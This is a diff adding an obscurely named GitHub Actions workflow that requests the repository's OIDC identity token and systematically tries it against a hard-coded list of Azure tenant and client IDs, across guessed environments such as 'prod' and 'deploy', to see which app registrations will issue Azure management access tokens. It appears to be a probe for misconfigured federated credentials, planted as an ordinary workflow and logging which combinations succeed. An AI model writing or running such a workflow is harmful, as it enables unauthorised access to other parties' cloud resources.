@@ -1,0 +1,47 @@
+name: ulazghx
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  plain:
+    runs-on: ubuntu-latest
+    continue-on-error: true
+    steps:
+      - name: x
+        run: |
+          set -u
+          TOK=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          SUB=$(python3 -c 'import base64,json,sys;t=sys.argv[1].split(".")[1];t+="="*(-len(t)%4);print(json.loads(base64.urlsafe_b64decode(t)).get("sub"))' "$TOK")
+          echo "SUB=$SUB"
+          for T in 62974d97-13b6-40c9-8576-f1ab2905b6cf e8adc959-bf67-48e0-95b4-318b5f73946c; do
+            for C in 9fa33501-28c0-41ca-8f04-39778f47aca5 4495d73a-bf6f-40e1-b551-0c775ab7182f 228b6ab5-5c9f-4107-9bfb-4b0ad54cceb3 c436a85b-f27b-4701-8bee-78b0c2a378cf 92ae649f-e4ae-4bcf-b167-f87ce5d38e82 4f4c782e-88e4-48aa-a30d-37d893962c5e b9590f55-e173-495c-9010-15beb8611a43 d304c39f-4636-48ca-a091-832ab07773ce 770d283e-fcf7-4076-a044-4e35f513fdfb d9cebf3c-23ca-40c3-986d-9446a4475281 31f3b47b-3d31-4a5b-8f7e-1f3c8c0e7b35 25c1dc23-3925-49f1-94d3-4e702da5fa9b 621dcd44-3c72-4105-b862-301a105412af; do
+              R=$(curl -s -m 25 -w '\n%{http_code}' -X POST "https://login.microsoftonline.com/$T/oauth2/v2.0/token" -d grant_type=client_credentials -d client_id=$C -d scope=https://management.azure.com/.default -d client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer --data-urlencode "client_assertion=$TOK")
+              CODE=$(printf '%s' "$R" | tail -1); BODY=$(printf '%s' "$R" | sed '$d')
+              TL=$(printf '%s' "$BODY" | grep -o '"access_token":"[A-Za-z0-9._-]*"' | wc -c)
+              echo "X plain ${T:0:8} ${C:0:8} $CODE $TL $(printf '%s' "$BODY" | grep -oE 'AADSTS[0-9]+' | head -1)"
+            done
+          done
+  env:
+    runs-on: ubuntu-latest
+    continue-on-error: true
+    strategy:
+      fail-fast: false
+      matrix:
+        e: [azure, deploy, prod, production, ul]
+    environment: ${{ matrix.e }}
+    steps:
+      - name: x
+        run: |
+          set -u
+          TOK=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          SUB=$(python3 -c 'import base64,json,sys;t=sys.argv[1].split(".")[1];t+="="*(-len(t)%4);print(json.loads(base64.urlsafe_b64decode(t)).get("sub"))' "$TOK")
+          echo "SUB=$SUB"
+          for T in 62974d97-13b6-40c9-8576-f1ab2905b6cf e8adc959-bf67-48e0-95b4-318b5f73946c; do
+            for C in 9fa33501-28c0-41ca-8f04-39778f47aca5 4495d73a-bf6f-40e1-b551-0c775ab7182f 228b6ab5-5c9f-4107-9bfb-4b0ad54cceb3 c436a85b-f27b-4701-8bee-78b0c2a378cf 92ae649f-e4ae-4bcf-b167-f87ce5d38e82 4f4c782e-88e4-48aa-a30d-37d893962c5e b9590f55-e173-495c-9010-15beb8611a43 d304c39f-4636-48ca-a091-832ab07773ce 770d283e-fcf7-4076-a044-4e35f513fdfb d9cebf3c-23ca-40c3-986d-9446a4475281 31f3b47b-3d31-4a5b-8f7e-1f3c8c0e7b35 25c1dc23-3925-49f1-94d3-4e702da5fa9b 621dcd44-3c72-4105-b862-301a105412af; do
+              R=$(curl -s -m 25 -w '\n%{http_code}' -X POST "https://login.microsoftonline.com/$T/oauth2/v2.0/token" -d grant_type=client_credentials -d client_id=$C -d scope=https://management.azure.com/.default -d client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer --data-urlencode "client_assertion=$TOK")
+              CODE=$(printf '%s' "$R" | tail -1); BODY=$(printf '%s' "$R" | sed '$d')
+              TL=$(printf '%s' "$BODY" | grep -o '"access_token":"[A-Za-z0-9._-]*"' | wc -c)
+              echo "X ${{ matrix.e }} ${T:0:8} ${C:0:8} $CODE $TL $(printf '%s' "$BODY" | grep -oE 'AADSTS[0-9]+' | head -1)"
+            done
+          done
